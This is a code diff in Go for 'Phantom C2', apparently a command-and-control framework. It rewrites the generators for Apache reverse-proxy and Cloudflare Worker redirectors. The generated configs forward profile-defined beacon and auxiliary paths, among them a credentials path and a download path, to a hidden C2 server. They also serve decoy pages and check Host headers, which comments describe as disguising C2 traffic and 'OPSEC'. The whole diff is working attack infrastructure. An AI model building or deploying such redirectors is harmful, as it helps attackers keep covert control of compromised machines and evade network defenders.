@@ -59,23 +59,18 @@ func GenerateRedirectorConfigs(cfg RedirectorConfig, outputDir string) (string, 
 
 // redirectorPaths resolves the beacon and auxiliary paths for a profile.
 func redirectorPaths(profileName string) (beacon, aux []string) {
-	reg := "/api/v1/auth"
-	chk := "/api/v1/status"
+	beacon = []string{"/api/v1/auth", "/api/v1/status"}
 	decoys := []string{"/api/v1/health", "/api/v1/version"}
 	if profileName != "" {
 		if p, err := LoadProfile(filepath.Join("configs", "profiles", profileName+".yaml")); err == nil && p != nil {
-			if p.RegisterURI != "" {
-				reg = p.RegisterURI
-			}
-			if p.CheckInURI != "" {
-				chk = p.CheckInURI
+			if uris := p.BeaconURIs(); len(uris) > 0 {
+				beacon = uris
 			}
 			if len(p.DecoyURIs) > 0 {
 				decoys = p.DecoyURIs
 			}
 		}
 	}
-	beacon = []string{reg, chk}
 	aux = append([]string{"/api/v1/update", "/api/v1/mobile/*", "/api/v1/creds", "/app", "/app/download", "/app/qr"}, decoys...)
 	return beacon, aux
 }
@@ -187,6 +182,24 @@ server {
 }
 
 func generateApacheConfig(cfg RedirectorConfig, dir string) (string, error) {
+	beacon, aux := redirectorPaths(cfg.ProfileName)
+
+	var rules strings.Builder
+	addRule := func(p string) {
+		match := p
+		if strings.HasSuffix(p, "/*") {
+			match = strings.TrimSuffix(p, "*")
+		}
+		fmt.Fprintf(&rules, "    ProxyPass %s http://%s:%s%s\n", match, cfg.C2Host, cfg.C2Port, match)
+		fmt.Fprintf(&rules, "    ProxyPassReverse %s http://%s:%s%s\n", match, cfg.C2Host, cfg.C2Port, match)
+	}
+	for _, p := range beacon {
+		addRule(p)
+	}
+	for _, p := range aux {
+		addRule(p)
+	}
+
 	config := fmt.Sprintf(`# Phantom C2 — Apache Reverse Proxy Redirector
 # Install: sudo apt install apache2
 # Enable:  sudo a2enmod proxy proxy_http rewrite ssl headers
@@ -213,18 +226,8 @@ func generateApacheConfig(cfg RedirectorConfig, dir string) (string, error) {
     # Only proxy requests that match C2 profile URIs
     ProxyPreserveHost On
 
-    # C2 API endpoints
-    ProxyPass /api/v1/ http://%s:%s/api/v1/
-    ProxyPassReverse /api/v1/ http://%s:%s/api/v1/
-
-    # Cloudflare-themed profile
-    ProxyPass /cdn-cgi/ http://%s:%s/cdn-cgi/
-    ProxyPassReverse /cdn-cgi/ http://%s:%s/cdn-cgi/
-
-    # Microsoft-themed profile
-    ProxyPass /common/oauth2/ http://%s:%s/common/oauth2/
-    ProxyPassReverse /common/oauth2/ http://%s:%s/common/oauth2/
-
+    # Profile routes (beacon + auxiliary)
+%s
     # ── Host Header Validation (OPSEC) ──
     RewriteEngine On
     RewriteCond %%{HTTP_HOST} !^%s$ [NC]
@@ -245,9 +248,7 @@ func generateApacheConfig(cfg RedirectorConfig, dir string) (string, error) {
 </VirtualHost>
 `, cfg.RedirDomain, cfg.RedirDomain,
 		cfg.RedirDomain, cfg.RedirDomain,
-		cfg.C2Host, cfg.C2Port, cfg.C2Host, cfg.C2Port,
-		cfg.C2Host, cfg.C2Port, cfg.C2Host, cfg.C2Port,
-		cfg.C2Host, cfg.C2Port, cfg.C2Host, cfg.C2Port,
+		rules.String(),
 		cfg.RedirDomain, // host header validation
 		cfg.RedirDomain, cfg.RedirDomain)
 
@@ -256,6 +257,13 @@ func generateApacheConfig(cfg RedirectorConfig, dir string) (string, error) {
 }
 
 func generateCloudflareWorker(cfg RedirectorConfig, dir string) (string, error) {
+	beacon, aux := redirectorPaths(cfg.ProfileName)
+
+	var quoted []string
+	for _, p := range append(append([]string{}, beacon...), aux...) {
+		quoted = append(quoted, "'"+strings.ReplaceAll(p, "'", "\\'")+"'")
+	}
+
 	worker := fmt.Sprintf(`// Phantom C2 — Cloudflare Worker Redirector
 // Deploy: wrangler publish
 // This runs on Cloudflare's edge, making your C2 traffic look like
@@ -277,9 +285,9 @@ async function handleRequest(request) {
   const url = new URL(request.url);
   const path = url.pathname;
 
-  // Only forward C2 paths to the backend
-  const c2Paths = ['/api/v1/', '/api/v2/', '/cdn-cgi/', '/common/oauth2/', '/v1.0/', '/connect/', '/app/'];
-  const isC2 = c2Paths.some(p => path.startsWith(p));
+  // Only forward C2 paths to the backend (from the active profile)
+  const c2Paths = [%s];
+  const isC2 = c2Paths.some(p => p.endsWith('/*') ? path.startsWith(p.slice(0, -1)) : path === p);
 
   if (isC2) {
     // Forward to real C2 server
@@ -318,7 +326,7 @@ function decoyResponse() {
     { status: 200, headers: { 'Content-Type': 'text/html' } }
   );
 }
-`, cfg.C2Host, cfg.C2Port)
+`, cfg.C2Host, cfg.C2Port, strings.Join(quoted, ", "))
 
 	// wrangler.toml
 	wrangler := fmt.Sprintf(`# Phantom C2 — Cloudflare Worker Config
